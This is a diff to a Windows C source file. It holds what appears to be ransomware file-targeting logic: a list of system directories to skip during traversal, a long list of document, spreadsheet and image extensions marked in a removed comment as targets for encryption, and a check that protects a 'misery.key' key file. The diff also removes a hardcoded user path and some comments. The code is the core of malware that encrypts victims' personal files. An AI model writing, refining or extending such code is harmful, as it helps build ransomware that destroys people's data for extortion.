@@ -6,14 +6,12 @@
 #include <shlwapi.h> // Required for StrStrIA
 #include <string.h>
 
-// Directories to skip during traversal
 const char *g_fops_skip_dirs[] = {
     "\\Windows", "\\System32", "\\SysWOW64", "\\Program Files", "\\Program Files (x86)",
     "\\AppData", "\\$Recycle.Bin", "\\Boot", "\\ProgramData\\Microsoft",
     "\\.venv", "\\node_modules", NULL
 };
 
-// Target extensions for encryption
 static const char *g_fops_target_exts[] = {
     ".doc",".docx",".xls",".xlsx",".ppt",".pptx",".pps",".ppsx",".pdf",
     ".txt",".rtf",".csv",".tsv",".jpg",".jpeg",".png",".gif",".bmp",".tif",".tiff",".raw",
@@ -33,14 +31,11 @@ static const char *g_fops_target_exts[] = {
 
 bool FopsIsKeyFilePath(const char *path) {
     if (!path || !*path) return false;
-    static const char *exactPaths[] = { "C:\\Users\\jahan\\OneDrive\\Desktop\\misery.key", NULL };
-    for (int i = 0; exactPaths[i]; i++) {
-        if (_stricmp(path, exactPaths[i]) == 0) return true;
-    }
-    size_t len = strlen(path);
     if (_stricmp(path, "misery.key") == 0) return true;
+    size_t len = strlen(path);
     if (len >= 12) {
-        if ((path[len - 11] == '\\' || path[len - 11] == '/') && _stricmp(path + len - 10, "misery.key") == 0)
+        if ((path[len - 11] == '\\' || path[len - 11] == '/') &&
+            _stricmp(path + len - 10, "misery.key") == 0)
             return true;
     }
     return false;
@@ -61,7 +56,6 @@ bool FopsDefaultShouldSkip(const WCHAR *path) {
     char narrow[FILEOPS_MAX_PATH];
     if (!WideCharToMultiByte(CP_UTF8, 0, path, -1, narrow, sizeof(narrow), NULL, NULL))
         return false;
-    // FIX: Use StrStrIA for case-insensitive comparison to prevent skipping failures on Windows
     for (int i = 0; g_fops_skip_dirs[i]; i++) {
         if (StrStrIA(narrow, g_fops_skip_dirs[i]) != NULL) return true;
     }
